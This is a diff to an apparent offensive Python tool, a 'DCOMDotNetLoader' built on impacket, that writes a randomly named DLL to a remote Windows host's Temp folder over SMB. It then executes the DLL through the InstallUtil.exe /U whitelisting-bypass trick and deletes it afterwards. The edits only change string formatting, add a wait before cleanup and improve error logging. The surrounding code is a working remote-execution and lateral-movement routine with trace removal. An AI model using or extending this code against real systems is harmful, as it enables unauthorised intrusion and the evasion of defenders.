@@ -438,12 +438,13 @@ class DCOMDotNetLoader:
         from impacket.smbconnection import SMBConnection
         import random
         import string
+        import time
         
         filename = ''.join(random.choices(string.ascii_lowercase, k=8)) + '.dll'
-        remote_path = f"C:\\Windows\\Temp\\{filename}"
-        smb_path = f"Windows\\Temp\\{filename}"
+        remote_path = "C:\\Windows\\Temp\\" + filename
+        smb_path = "Windows\\Temp\\" + filename
         
-        logger.info(f"Writing assembly to {remote_path}...")
+        logger.info("Writing assembly to " + remote_path + "...")
         
         try:
             smb = SMBConnection(self.target, self.target)
@@ -457,15 +458,20 @@ class DCOMDotNetLoader:
             
             logger.info("[+] Assembly written")
             
-            command = f"C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\InstallUtil.exe /logfile= /LogToConsole=false /U {remote_path}"
+            command = "C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\InstallUtil.exe /logfile= /LogToConsole=false /U " + remote_path
             success = self.execute_shellcommand(command)
             
+            # Wait for InstallUtil to complete before cleanup
+            logger.info("[*] Waiting for execution to complete...")
+            time.sleep(5)
+            
+            # Cleanup
             logger.info("Cleaning up...")
             try:
                 smb.deleteFile(share, smb_path)
                 logger.info("[+] File deleted")
-            except:
-                logger.warning("[-] Cleanup failed")
+            except Exception as e:
+                logger.warning("[-] Cleanup failed: " + str(e))
                 
             smb.disconnectTree(tid)
             smb.close()
@@ -473,7 +479,7 @@ class DCOMDotNetLoader:
             return success
             
         except Exception as e:
-            logger.error(f"[-] SMB operation failed: {e}")
+            logger.error("[-] SMB operation failed: " + str(e))
             import traceback
             traceback.print_exc()
             return False
